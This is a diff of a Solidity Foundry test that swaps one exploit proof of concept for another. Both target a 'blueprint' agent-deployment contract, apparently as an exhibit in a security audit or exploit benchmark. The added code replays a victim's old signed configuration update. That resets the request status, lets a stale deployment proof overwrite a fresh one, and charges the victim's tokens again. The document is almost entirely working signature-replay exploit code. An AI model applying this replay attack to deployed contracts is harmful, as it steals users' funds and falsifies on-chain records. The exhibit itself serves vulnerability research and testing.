@@ -3,96 +3,83 @@ pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
 
-interface IBlueprintStatus_112_L10_r1 {
-    function requestDeploymentStatus(bytes32 requestID) external view returns (uint8, address);
-}
-
-contract Exploit_112_L10_r1 is ExhibitHarness {
-    uint256 private constant COST = 100 ether;
-
-    function exploit() internal override {
-        uint256 pk = 0xA11CE;
-        address alice = vm.addr(pk);
-        address bob = vm.addr(0xB0B);
-
-        _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-
-        _configurePayment();
-        _fundAndApprove(alice);
-
-        _victim(alice);
-        _attacker(bob);
-        _protocol(address(blueprint));
-
-        bytes32 requestID = _createAgent(alice);
-        _directUpdate(alice, requestID);
-
-        bytes memory sig = _signUpdate(pk, "config2");
-        _withSigUpdate(bob, requestID, "config2", sig);
-        _submitProof(requestID, "proof1");
-
-        uint256 balBefore = mockToken.balanceOf(alice);
-
-        vm.prank(bob);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, requestID, "config2", sig
-        );
-
-        assertEq(mockToken.balanceOf(alice), balBefore - COST, "replay did not charge victim");
-
-        (uint8 status, ) = IBlueprintStatus_112_L10_r1(address(blueprint)).requestDeploymentStatus(requestID);
-        assertEq(status, 2, "status not reset to Pickup");
-    }
-
-    function _configurePayment() private {
+contract Exploit_112_L02_r1 is ExhibitHarness {
+    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), COST);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100);
     }
 
-    function _fundAndApprove(address alice) private {
-        mockToken.mint(alice, 1000 ether);
-        vm.prank(alice);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createAgent(address alice) private returns (bytes32 requestID) {
+    function _createAndPickup(address alice) private returns (bytes32 requestID) {
         vm.prank(alice);
         requestID = blueprint.createAgentWithToken(
-            projectId, "proposal", workerAddress, "server", address(mockToken)
+            projectId, "proposal", address(0), "server", address(mockToken)
         );
+
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(projectId, requestID);
     }
 
-    function _directUpdate(address alice, bytes32 requestID) private {
-        vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfig(
-            address(mockToken), projectId, requestID, "config1"
-        );
-    }
-
-    function _signUpdate(uint256 pk, string memory config) private view returns (bytes memory) {
+    function _signConfig(uint256 pk, string memory cfg) private view returns (bytes memory) {
         bytes32 digest = blueprint.getRequestDeploymentDigest(
-            projectId, config, "app.crestal.network"
+            projectId, cfg, "app.crestal.network"
         );
         (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
         return abi.encodePacked(r, s, v);
     }
 
-    function _withSigUpdate(
+    function _updateWithSig(
         address caller,
         bytes32 requestID,
-        string memory config,
+        string memory cfg,
         bytes memory sig
     ) private {
         vm.prank(caller);
         blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, requestID, config, sig
+            address(mockToken), projectId, requestID, cfg, sig
         );
     }
 
-    function _submitProof(bytes32 requestID, string memory proof) private {
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+
+        uint256 alicePk = 0xA11CE;
+        address alice = vm.addr(alicePk);
+        address bob = address(0xB0B);
+
+        _setupPayment();
+
+        mockToken.mint(alice, 1000);
+        vm.prank(alice);
+        mockToken.approve(address(blueprint), 1000);
+
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
+
+        bytes32 requestID = _createAndPickup(alice);
+
+        string memory oldCfg = "old-config";
+        string memory newCfg = "new-config";
+        bytes memory oldSig = _signConfig(alicePk, oldCfg);
+        bytes memory newSig = _signConfig(alicePk, newCfg);
+
+        _updateWithSig(bob, requestID, oldCfg, oldSig);
+        _updateWithSig(bob, requestID, newCfg, newSig);
+
         vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(projectId, requestID, proof);
+        blueprint.submitProofOfDeployment(projectId, requestID, "new-proof");
+        assertEq(blueprint.getDeploymentProof(requestID), "new-proof");
+
+        // Replay the old signed update; this resets GeneratedProof -> Pickup.
+        _updateWithSig(bob, requestID, oldCfg, oldSig);
+
+        // Worker can now overwrite the fresh proof with a stale one.
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(projectId, requestID, "stale-proof");
+
+        assertEq(blueprint.getDeploymentProof(requestID), "stale-proof");
+        assertEq(mockToken.balanceOf(alice), 700);
     }
 }
